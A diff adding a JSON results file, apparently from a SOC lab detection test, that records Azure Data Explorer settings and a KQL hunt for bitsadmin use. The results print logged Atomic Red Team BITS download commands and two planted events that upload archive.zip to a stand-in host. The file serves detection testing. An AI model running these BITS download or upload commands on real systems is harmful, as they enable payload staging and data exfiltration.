@@ -1,0 +1,273 @@
+{
+  "dataset_sha256": "814d5b4e9d6f76d90fc2f08c12427557596080813cf042de4adbcf97cf47a6ac",
+  "source_events": 130,
+  "limits": {
+    ".show version": [
+      {
+        "BuildVersion": "1.0.9847.27102",
+        "BuildTime": "2026-12-17 15:03:24+00:00",
+        "ServiceType": "Engine",
+        "ProductVersion": "2026.12.17.1457-2650-c6e893c-WeeklyStaging",
+        "ServiceOffering": "{\"Type\":\"Azure Data Explorer Personal\"}"
+      }
+    ],
+    ".show capacity": [
+      {
+        "Resource": "Ingestions",
+        "Total": 3,
+        "Consumed": 0,
+        "Remaining": 3,
+        "Origin": "CapacityPolicy/Ingestion"
+      },
+      {
+        "Resource": "ExtentsMerge",
+        "Total": 1,
+        "Consumed": 0,
+        "Remaining": 1,
+        "Origin": "CapacityPolicy/MergeOrRebuild"
+      },
+      {
+        "Resource": "TablePurge",
+        "Total": 1,
+        "Consumed": 0,
+        "Remaining": 1,
+        "Origin": "CapacityPolicy/Purge"
+      },
+      {
+        "Resource": "DataExport",
+        "Total": 1,
+        "Consumed": 0,
+        "Remaining": 1,
+        "Origin": "CapacityPolicy/Export"
+      },
+      {
+        "Resource": "ExtentsPartition",
+        "Total": 1,
+        "Consumed": 0,
+        "Remaining": 1,
+        "Origin": "CapacityPolicy/ExtentsPartition"
+      },
+      {
+        "Resource": "MaterializedView",
+        "Total": 1,
+        "Consumed": 0,
+        "Remaining": 1,
+        "Origin": "CapacityPolicy/MaterializedView"
+      },
+      {
+        "Resource": "StreamingIngestionPostProcessing",
+        "Total": 4,
+        "Consumed": 0,
+        "Remaining": 4,
+        "Origin": "CapacityPolicy/StreamingIngestionPostProcessing"
+      },
+      {
+        "Resource": "StoredQueryResults",
+        "Total": 3,
+        "Consumed": 0,
+        "Remaining": 3,
+        "Origin": "CapacityPolicy/StoredQueryResults"
+      },
+      {
+        "Resource": "Queries",
+        "Total": 40,
+        "Consumed": 0,
+        "Remaining": 40,
+        "Origin": "RequestRateLimitPolicy/WorkloadGroup/default"
+      },
+      {
+        "Resource": "PurgeStorageArtifactsCleanup",
+        "Total": 2,
+        "Consumed": 0,
+        "Remaining": 2,
+        "Origin": "CapacityPolicy/PurgeStorageArtifactsCleanup"
+      },
+      {
+        "Resource": "PeriodicStorageArtifactsCleanup",
+        "Total": 2,
+        "Consumed": 0,
+        "Remaining": 2,
+        "Origin": "CapacityPolicy/PeriodicStorageArtifactsCleanup"
+      },
+      {
+        "Resource": "Mirroring",
+        "Total": 1,
+        "Consumed": 0,
+        "Remaining": 1,
+        "Origin": "CapacityPolicy/Mirroring"
+      },
+      {
+        "Resource": "QueryAcceleration",
+        "Total": 2,
+        "Consumed": 0,
+        "Remaining": 2,
+        "Origin": "CapacityPolicy/QueryAcceleration"
+      },
+      {
+        "Resource": "AsyncUpdatePolicy",
+        "Total": 3,
+        "Consumed": 0,
+        "Remaining": 3,
+        "Origin": "CapacityPolicy/AsyncUpdatePolicy"
+      },
+      {
+        "Resource": "GraphSnapshot",
+        "Total": 5,
+        "Consumed": 0,
+        "Remaining": 5,
+        "Origin": "CapacityPolicy/GraphSnapshot"
+      }
+    ],
+    ".show cluster": [
+      {
+        "NodeId": "0",
+        "Address": "",
+        "Name": "",
+        "StartTime": "2026-12-24 05:57:55.974621+00:00",
+        "IsAdmin": true,
+        "MachineTotalMemory": 8589934592,
+        "MachineAvailableMemory": 6822756352,
+        "ProcessorCount": 4,
+        "EnvironmentDescription": "",
+        "ProductVersion": "2026.12.17.1457-2650-c6e893c-WeeklyStaging",
+        "Reserved0": 0
+      }
+    ],
+    ".show database <db> details": "not available: Syntax error: A recognition error occurred.",
+    ".show table Phase0Sysmon details": [
+      {
+        "TableName": "Phase0Sysmon",
+        "DatabaseName": "soclab",
+        "Folder": null,
+        "DocString": null,
+        "TotalExtents": 0,
+        "TotalExtentSize": 0.0,
+        "TotalOriginalSize": 0.0,
+        "TotalRowCount": 0,
+        "HotExtents": 0,
+        "HotExtentSize": 0.0,
+        "HotOriginalSize": 0.0,
+        "HotRowCount": 0,
+        "RetentionPolicy": "{\r\n  \"SoftDeletePeriod\": \"36500.00:00:00\",\r\n  \"Recoverability\": \"Disabled\"\r\n}",
+        "CachingPolicy": "{\r\n  \"DataHotSpan\": \"3650.00:00:00\",\r\n  \"IndexHotSpan\": \"3650.00:00:00\"\r\n}",
+        "ShardingPolicy": "{\r\n  \"ShardEngineMaxRowCount\": 1048576,\r\n  \"ShardEngineMaxExtentSizeInMb\": 8192,\r\n  \"ShardEngineMaxOriginalSizeInMb\": 3072,\r\n  \"UseShardEngine\": true\r\n}",
+        "MergePolicy": "{\r\n  \"RowCountUpperBoundForMerge\": 16000000,\r\n  \"OriginalSizeMBUpperBoundForMerge\": 30000,\r\n  \"MaxExtentsToMerge\": 100,\r\n  \"MaxRangeInHours\": 24,\r\n  \"AllowRebuild\": true,\r\n  \"AllowMerge\": true,\r\n  \"Lookback\": {\r\n    \"Kind\": \"Default\",\r\n    \"CustomPeriod\": null\r\n  },\r\n  \"Origin\": \"Default\"\r\n}",
+        "StreamingIngestionPolicy": "null",
+        "IngestionBatchingPolicy": "{\r\n  \"MaximumBatchingTimeSpan\": \"00:00:20\",\r\n  \"MaximumNumberOfItems\": 500,\r\n  \"MaximumRawDataSizeMB\": 1024,\r\n  \"Origin\": 2\r\n}",
+        "MinExtentsCreationTime": null,
+        "MaxExtentsCreationTime": "0001-01-01 00:00:00+00:00",
+        "RowOrderPolicy": "null",
+        "TableId": "c7e0e0c2-5e8f-446e-b00f-067110431e20",
+        "RowLevelSecurityPolicy": "null",
+        "AutoDeletePolicy": "null",
+        "UpdatePolicy": "null",
+        "UpdatePolicyStates": "null"
+      }
+    ],
+    ".show database <db> policy retention": [
+      {
+        "PolicyName": "RetentionPolicy",
+        "EntityName": "[soclab]",
+        "Policy": "{\r\n  \"SoftDeletePeriod\": \"36500.00:00:00\",\r\n  \"Recoverability\": \"Disabled\"\r\n}",
+        "ChildEntities": "[\r\n  \"Phase0Sysmon\"\r\n]",
+        "EntityType": "Database",
+        "EffectivePolicy": "{\r\n  \"SoftDeletePeriod\": \"36500.00:00:00\",\r\n  \"Recoverability\": \"Disabled\"\r\n}"
+      }
+    ],
+    ".show database <db> policy caching": [
+      {
+        "PolicyName": "CachingPolicy",
+        "EntityName": "[soclab]",
+        "Policy": "null",
+        "ChildEntities": "[\r\n  \"Phase0Sysmon\"\r\n]",
+        "EntityType": "Database",
+        "EffectivePolicy": "{\r\n  \"DataHotSpan\": {\r\n    \"Value\": \"3650.00:00:00\"\r\n  },\r\n  \"IndexHotSpan\": {\r\n    \"Value\": \"3650.00:00:00\"\r\n  }\r\n}"
+      }
+    ],
+    ".show ingestion failures": []
+  },
+  "upload_seconds": 3.6,
+  "ingest_seconds_to_queryable": 26.0,
+  "rows_in_kusto": 130,
+  "query": "Phase0Sysmon\n| where EventID == 1\n| extend Image = tostring(EventData.Image), CommandLine = tostring(EventData.CommandLine), ParentImage = tostring(EventData.ParentImage)\n| where Image endswith @\"\\bitsadmin.exe\" or CommandLine has_any (\"bitsadmin\", \"Start-BitsTransfer\")\n| project TimeCreated, Computer, Image, CommandLine, ParentImage\n| order by TimeCreated asc",
+  "query_rows": [
+    {
+      "TimeCreated": "2021-03-30 16:33:11.080120+00:00",
+      "Computer": "win-dc-877.attackrange.local",
+      "Image": "C:\\Windows\\System32\\cmd.exe",
+      "CommandLine": "\"C:\\Windows\\system32\\cmd.exe\" /c \"bitsadmin.exe /transfer /Download /priority Foreground https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md %%temp%%\\bitsadmin1_flag.ps1\" ",
+      "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+    },
+    {
+      "TimeCreated": "2021-03-30 16:33:11.092786+00:00",
+      "Computer": "win-dc-877.attackrange.local",
+      "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+      "CommandLine": "bitsadmin.exe  /transfer /Download /priority Foreground https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\bitsadmin1_flag.ps1 ",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+    },
+    {
+      "TimeCreated": "2021-03-30 16:33:11.591927+00:00",
+      "Computer": "win-dc-877.attackrange.local",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" & {Start-BitsTransfer -Priority foreground -Source https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md -Destination $env:TEMP\\bitsadmin2_flag.ps1} ",
+      "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+    },
+    {
+      "TimeCreated": "2021-03-30 16:33:12.371784+00:00",
+      "Computer": "win-dc-877.attackrange.local",
+      "Image": "C:\\Windows\\System32\\cmd.exe",
+      "CommandLine": "\"C:\\Windows\\system32\\cmd.exe\" /c \"bitsadmin.exe /create AtomicBITS & bitsadmin.exe /addfile AtomicBITS https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md %%temp%%\\bitsadmin3_flag.ps1 & bitsadmin.exe /setnotifycmdline AtomicBITS C:\\Windows\\system32\\notepad.exe \"\" & bitsadmin.exe /resume AtomicBITS & timeout 5 & bitsadmin.exe /complete AtomicBITS\" ",
+      "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+    },
+    {
+      "TimeCreated": "2021-03-30 16:33:12.378141+00:00",
+      "Computer": "win-dc-877.attackrange.local",
+      "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+      "CommandLine": "bitsadmin.exe  /create AtomicBITS ",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+    },
+    {
+      "TimeCreated": "2021-03-30 16:33:12.406161+00:00",
+      "Computer": "win-dc-877.attackrange.local",
+      "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+      "CommandLine": "bitsadmin.exe  /addfile AtomicBITS https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\bitsadmin3_flag.ps1 ",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+    },
+    {
+      "TimeCreated": "2021-03-30 16:33:12.439571+00:00",
+      "Computer": "win-dc-877.attackrange.local",
+      "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+      "CommandLine": "bitsadmin.exe  /setnotifycmdline AtomicBITS C:\\Windows\\system32\\notepad.exe \"\" ",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+    },
+    {
+      "TimeCreated": "2021-03-30 16:33:12.469317+00:00",
+      "Computer": "win-dc-877.attackrange.local",
+      "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+      "CommandLine": "bitsadmin.exe  /resume AtomicBITS ",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+    },
+    {
+      "TimeCreated": "2021-03-30 16:33:17.218511+00:00",
+      "Computer": "win-dc-877.attackrange.local",
+      "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+      "CommandLine": "bitsadmin.exe  /complete AtomicBITS ",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+    },
+    {
+      "TimeCreated": "2026-11-11 21:15:00+00:00",
+      "Computer": "win-dc-877.attackrange.local",
+      "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+      "CommandLine": "bitsadmin.exe /transfer \"UploadJob\" /upload https://example.invalid/upload C:\\Users\\Public\\Documents\\archive.zip",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+    },
+    {
+      "TimeCreated": "2026-11-11 21:16:00+00:00",
+      "Computer": "win-dc-877.attackrange.local",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -NoProfile -Command \"Start-BitsTransfer -Source C:\\Users\\Public\\Documents\\archive.zip -Destination https://example.invalid/archive.zip -TransferType Upload\"",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe"
+    }
+  ],
+  "query_seconds": 0.25
+}
